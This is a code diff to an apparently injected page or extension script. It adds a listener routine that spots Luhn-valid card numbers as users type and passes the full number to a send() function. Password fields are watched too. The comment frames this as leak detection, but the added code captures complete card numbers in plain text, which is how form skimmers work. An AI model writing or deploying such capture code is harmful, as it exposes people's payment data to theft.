@@ -29,7 +29,21 @@
     if (!e.isTrusted) return;
     if (!typed) { typed = true; send({ t: 'typed' }); }
     if (e.target.type === 'password') watch(e.target);
+    else if (e.target.value && e.target.value.length >= 13) card(e.target);
   }, true);
+  // A card number, by its check digit. The network watch then notices if the page sends it somewhere odd.
+  let lastCard = '';
+  function card(el) {
+    const v = el.value.trim();
+    if (!/^[2-6][\d -]{12,22}$/.test(v)) return;
+    const d = v.replace(/\D/g, '');
+    if (d === lastCard || d.length < 13 || d.length > 19) return;
+    let sum = 0;
+    for (let i = 0; i < d.length; i++) { let n = +d[d.length - 1 - i]; if (i % 2 && (n *= 2) > 9) n -= 9; sum += n; }
+    if (sum % 10) return;
+    lastCard = d;
+    send({ t: 'card', value: v });
+  }
   const watched = new WeakSet();
   function watch(el) {
     if (watched.has(el)) return;
